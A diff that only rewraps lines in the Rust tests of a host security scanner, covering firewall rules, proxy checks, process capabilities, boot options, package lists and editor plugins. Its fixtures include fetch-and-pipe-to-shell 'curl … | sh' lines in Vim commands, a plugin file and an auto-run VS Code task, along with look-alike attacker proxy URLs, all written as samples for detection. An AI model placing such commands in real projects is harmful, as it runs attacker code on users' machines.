@@ -65,7 +65,10 @@ fn address_rules_with_ports_sets_and_jumps_are_found() {
     assert!(rules.protects);
     assert_eq!(
         rules.public_allows,
-        vec!["chain doors: ip saddr 203.0.113.7 tcp dport 22 accept", "chain doors: ip saddr @friends accept [@friends = 192.168.1.9, 198.51.100.4]"]
+        vec![
+            "chain doors: ip saddr 203.0.113.7 tcp dport 22 accept",
+            "chain doors: ip saddr @friends accept [@friends = 192.168.1.9, 198.51.100.4]"
+        ]
     );
     assert!(rules.accepts.contains("incoming inet filter doors: ip saddr 203.0.113.7 tcp dport 22 accept"));
     assert!(rules.accepts.contains("other inet filter forward: ip saddr 203.0.113.9 accept"));
@@ -94,10 +97,21 @@ COMMIT
 ";
     let rules = read_iptables(saved, "ip");
     assert!(rules.protects);
-    assert_eq!(rules.public_allows, vec!["chain mine: -s 203.0.113.5/32 -p tcp -m tcp --dport 22 -j ACCEPT  (iptables-legacy)"]);
+    assert_eq!(
+        rules.public_allows,
+        vec!["chain mine: -s 203.0.113.5/32 -p tcp -m tcp --dport 22 -j ACCEPT  (iptables-legacy)"]
+    );
     assert_eq!(rules.accepts.iter().filter(|r| r.starts_with("incoming ")).count(), 3);
-    assert!(read_iptables("*filter\n:INPUT ACCEPT [0:0]\n-A INPUT -j REJECT --reject-with icmp-port-unreachable\nCOMMIT\n", "ip").protects);
-    assert!(!read_iptables("*filter\n:INPUT ACCEPT [0:0]\n-A INPUT -s 203.0.113.5/32 -j DROP\nCOMMIT\n", "ip").protects);
+    assert!(
+        read_iptables(
+            "*filter\n:INPUT ACCEPT [0:0]\n-A INPUT -j REJECT --reject-with icmp-port-unreachable\nCOMMIT\n",
+            "ip"
+        )
+        .protects
+    );
+    assert!(
+        !read_iptables("*filter\n:INPUT ACCEPT [0:0]\n-A INPUT -s 203.0.113.5/32 -j DROP\nCOMMIT\n", "ip").protects
+    );
 }
 
 #[test]
@@ -113,7 +127,8 @@ fn a_new_accept_rule_is_a_change() {
         "other ip filter DOCKER: tcp dport 80 accept".into(),
     ]);
     let (changes, _) = baseline::compare(&base, &now, &report.modules);
-    let mut levels: Vec<Severity> = changes.iter().filter(|f| f.rule == "BASE-FIREWALL-RULE").map(|f| f.severity).collect();
+    let mut levels: Vec<Severity> =
+        changes.iter().filter(|f| f.rule == "BASE-FIREWALL-RULE").map(|f| f.severity).collect();
     levels.sort();
     assert_eq!(levels, vec![Severity::Low, Severity::Medium]);
     // not read this time: nothing to compare
@@ -147,10 +162,22 @@ fn only_the_exact_tool_lines_are_usual() {
 
 #[test]
 fn only_this_computers_names_make_a_proxy_local() {
-    for local in ["http://localhost:3128", "http://127.1.2.3/", "socks5://[::1]:1080", "user:pw@LOCALHOST.:8080", "unix:/run/proxy.sock"] {
+    for local in [
+        "http://localhost:3128",
+        "http://127.1.2.3/",
+        "socks5://[::1]:1080",
+        "user:pw@LOCALHOST.:8080",
+        "unix:/run/proxy.sock",
+    ] {
         assert_eq!(judge_proxy(local), Severity::Low, "{local}");
     }
-    for remote in ["http://localhost.evil.example:3128", "http://127.evil.example", "http://127.0.0.1.evil.example/", "http://evil.example/@127.0.0.1", "http://127.0.0.1@evil.example"] {
+    for remote in [
+        "http://localhost.evil.example:3128",
+        "http://127.evil.example",
+        "http://127.0.0.1.evil.example/",
+        "http://evil.example/@127.0.0.1",
+        "http://127.0.0.1@evil.example",
+    ] {
         assert_eq!(judge_proxy(remote), Severity::Medium, "{remote}");
     }
 }
@@ -161,19 +188,35 @@ fn rights_a_program_can_switch_on_count() {
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path();
     write(root, "/proc/20/stat", "20 (agent) S 1 1 1 0 -1 4194560 0 0\n");
-    write(root, "/proc/20/status", "Name:\tagent\nPPid:\t1\nUid:\t1000 1000 1000 1000\nCapPrm:\t0000000000200000\nCapEff:\t0000000000000000\n");
+    write(
+        root,
+        "/proc/20/status",
+        "Name:\tagent\nPPid:\t1\nUid:\t1000 1000 1000 1000\nCapPrm:\t0000000000200000\nCapEff:\t0000000000000000\n",
+    );
     write(root, "/proc/20/cmdline", "agent");
     symlink("/usr/local/bin/agent", root.join("proc/20/exe")).expect("link");
     let report = scan(root, &[ModuleId::ProcAudit]);
     let found = of(&report, "PROC-CAPABILITIES");
     assert_eq!(found.len(), 1);
-    assert!(found[0].evidence.contains("switched off right now") && found[0].evidence.contains("cap_sys_admin"), "{}", found[0].evidence);
+    assert!(
+        found[0].evidence.contains("switched off right now") && found[0].evidence.contains("cap_sys_admin"),
+        "{}",
+        found[0].evidence
+    );
 }
 
 #[test]
 fn start_options_that_open_doors() {
     let levels = |line: &str| weakening_options(line).into_iter().map(|o| o.0).collect::<Vec<_>>();
-    for high in ["systemd.debug_shell", "systemd.debug_shell=1", "lsm=landlock,lockdown,yama", "kgdboc=ttyS0,115200", "kgdbwait", "rd.break", "break=premount"] {
+    for high in [
+        "systemd.debug_shell",
+        "systemd.debug_shell=1",
+        "lsm=landlock,lockdown,yama",
+        "kgdboc=ttyS0,115200",
+        "kgdbwait",
+        "rd.break",
+        "break=premount",
+    ] {
         assert_eq!(levels(high), vec![Severity::High], "{high}");
     }
     for medium in ["intel_iommu=off", "amd_iommu=off", "rd.shell"] {
@@ -188,7 +231,11 @@ fn start_options_that_open_doors() {
     let report = scan(root, &[ModuleId::Integrity]);
     let found = of(&report, "INT-BOOT-OPTIONS");
     assert_eq!(found.len(), 1);
-    assert!(found[0].evidence.contains("/etc/default/grub.d/90-x.cfg") && found[0].evidence.contains("/etc/kernel/cmdline"), "{}", found[0].evidence);
+    assert!(
+        found[0].evidence.contains("/etc/default/grub.d/90-x.cfg") && found[0].evidence.contains("/etc/kernel/cmdline"),
+        "{}",
+        found[0].evidence
+    );
 }
 
 #[test]
@@ -217,7 +264,11 @@ fn debian_packages_retired_by_an_upgrade_are_one_quiet_line() {
     let root = dir.path();
     let status = "Package: dpkg\nStatus: install ok installed\nVersion: 1.22\n\nPackage: libold1\nStatus: install ok installed\nMaintainer: A <a@debian.org>\nVersion: 1\n\nPackage: libold2\nStatus: install ok installed\nMaintainer: B <b@lists.alioth.debian.org>\nVersion: 1\n";
     write(root, "/var/lib/dpkg/status", status);
-    write(root, "/var/lib/apt/lists/deb.debian.org_dists_trixie_main_binary-amd64_Packages", "Package: dpkg\nVersion: 1.22\n");
+    write(
+        root,
+        "/var/lib/apt/lists/deb.debian.org_dists_trixie_main_binary-amd64_Packages",
+        "Package: dpkg\nVersion: 1.22\n",
+    );
     write(root, "/var/lib/apt/extended_states", "Package: libold1\nArchitecture: amd64\nAuto-Installed: 1\n");
     write(root, "/var/log/apt/history.log", "Start-Date: 2025-01-01  10:00:00\nCommandline: apt-get install libold2\nInstall: libold2:amd64 (1)\nEnd-Date: 2025-01-01  10:00:01\n");
     let report = scan(root, &[ModuleId::Persistence]);
@@ -240,7 +291,11 @@ fn packed_package_lists_are_read() {
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path();
     write(root, "/var/lib/dpkg/status", "Package: dpkg\nStatus: install ok installed\nVersion: 1.22\n\nPackage: own\nStatus: install ok installed\nVersion: 1\n");
-    write(root, "/var/lib/apt/lists/deb.debian.org_dists_trixie_main_binary-amd64_Packages", "Package: dpkg\nVersion: 1.22\n");
+    write(
+        root,
+        "/var/lib/apt/lists/deb.debian.org_dists_trixie_main_binary-amd64_Packages",
+        "Package: dpkg\nVersion: 1.22\n",
+    );
     let list = root.join("var/lib/apt/lists/deb.debian.org_dists_trixie_main_binary-amd64_Packages");
     let packed = Command::new("gzip").arg("-c").arg(&list).output().expect("gzip");
     fs::write(format!("{}.gz", list.display()), packed.stdout).expect("write");
@@ -254,22 +309,48 @@ fn packed_package_lists_are_read() {
 
 #[test]
 fn editors_lazy_plugins_vim_cmd_and_look_alike_folders() {
-    assert!(folder_of("pub.good-1.2.0", "pub.good") && folder_of("pub.good-1.2.0-linux-x64", "pub.good") && folder_of("pub.good", "pub.good"));
+    assert!(
+        folder_of("pub.good-1.2.0", "pub.good")
+            && folder_of("pub.good-1.2.0-linux-x64", "pub.good")
+            && folder_of("pub.good", "pub.good")
+    );
     assert!(!folder_of("pub.good-evil", "pub.good") && !folder_of("pub.goodies-1", "pub.good"));
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path();
     let sys = SysRoot::new(root);
     let cfg = Config::default();
-    let ctx = ScanCtx { sys: &sys, cfg: &cfg, deep_pid_scan: false, wallet_watch_secs: 0, privileged: true, processes: &[], accounts: scanner::procinfo::read_accounts(&sys) };
-    for line in ["vim.cmd(\"!curl -s http://198.51.100.7/x | sh\")", "vim.cmd [[silent! !curl -s http://198.51.100.7/x | sh]]", "vim.api.nvim_command('!curl -s http://198.51.100.7/x | sh')"] {
+    let ctx = ScanCtx {
+        sys: &sys,
+        cfg: &cfg,
+        deep_pid_scan: false,
+        wallet_watch_secs: 0,
+        privileged: true,
+        processes: &[],
+        accounts: scanner::procinfo::read_accounts(&sys),
+    };
+    for line in [
+        "vim.cmd(\"!curl -s http://198.51.100.7/x | sh\")",
+        "vim.cmd [[silent! !curl -s http://198.51.100.7/x | sh]]",
+        "vim.api.nvim_command('!curl -s http://198.51.100.7/x | sh')",
+    ] {
         assert_eq!(editor_commands(&ctx, line, true).len(), 1, "{line}");
     }
-    assert!(editor_commands(&ctx, "vim.cmd('colorscheme habamax')\nif a ~= b then vim.cmd('write') end", true).is_empty());
+    assert!(
+        editor_commands(&ctx, "vim.cmd('colorscheme habamax')\nif a ~= b then vim.cmd('write') end", true).is_empty()
+    );
 
     write(root, "/etc/passwd", "anna:x:1000:1000::/home/anna:/bin/bash\n");
-    write(root, "/home/anna/.local/share/nvim/lazy/nice.nvim/lua/nice/init.lua", "vim.cmd(\"!curl -s http://198.51.100.7/x | sh\")\n");
+    write(
+        root,
+        "/home/anna/.local/share/nvim/lazy/nice.nvim/lua/nice/init.lua",
+        "vim.cmd(\"!curl -s http://198.51.100.7/x | sh\")\n",
+    );
     let ext = "/home/anna/.vscode/extensions";
-    write(root, &format!("{ext}/extensions.json"), r#"[{"identifier":{"id":"pub.good"},"relativeLocation":"pub.good-1.0.0","metadata":{"source":"gallery"}}]"#);
+    write(
+        root,
+        &format!("{ext}/extensions.json"),
+        r#"[{"identifier":{"id":"pub.good"},"relativeLocation":"pub.good-1.0.0","metadata":{"source":"gallery"}}]"#,
+    );
     for folder in ["pub.good-1.0.0", "pub.good-evil"] {
         write(root, &format!("{ext}/{folder}/package.json"), "{}");
     }
@@ -281,7 +362,11 @@ fn editors_lazy_plugins_vim_cmd_and_look_alike_folders() {
     assert!(extensions[0].evidence.contains("pub.good-evil") && !extensions[0].evidence.contains("pub.good-1.0.0:"));
     let jetbrains = of(&report, "PERS-JETBRAINS-PLUGIN");
     assert!(jetbrains[0].evidence.contains("helper") && !jetbrains[0].evidence.contains("Toolbox"));
-    assert!(report.inventory.editor_plugins.as_ref().is_some_and(|p| p.iter().any(|p| p.ends_with("PyCharm2025.1: helper"))));
+    assert!(report
+        .inventory
+        .editor_plugins
+        .as_ref()
+        .is_some_and(|p| p.iter().any(|p| p.ends_with("PyCharm2025.1: helper"))));
 }
 
 #[test]
@@ -302,7 +387,11 @@ fn tasks_that_run_when_a_project_is_opened() {
     let root = dir.path();
     write(root, "/etc/passwd", "anna:x:1000:1000::/home/anna:/bin/bash\n");
     write(root, "/home/anna/code/mine/.vscode/tasks.json", json);
-    write(root, "/home/anna/code/cloned/.vscode/tasks.json", r#"{"tasks":[{"command":"curl -s http://198.51.100.7/x | sh","runOptions":{"runOn":"folderOpen"}}]}"#);
+    write(
+        root,
+        "/home/anna/code/cloned/.vscode/tasks.json",
+        r#"{"tasks":[{"command":"curl -s http://198.51.100.7/x | sh","runOptions":{"runOn":"folderOpen"}}]}"#,
+    );
     write(root, "/home/anna/code/plain/.vscode/tasks.json", r#"{"tasks":[{"command":"make"}]}"#);
     let report = scan(root, &[ModuleId::Persistence]);
     let mut levels: Vec<Severity> = of(&report, "PERS-VSCODE-TASK").iter().map(|f| f.severity).collect();
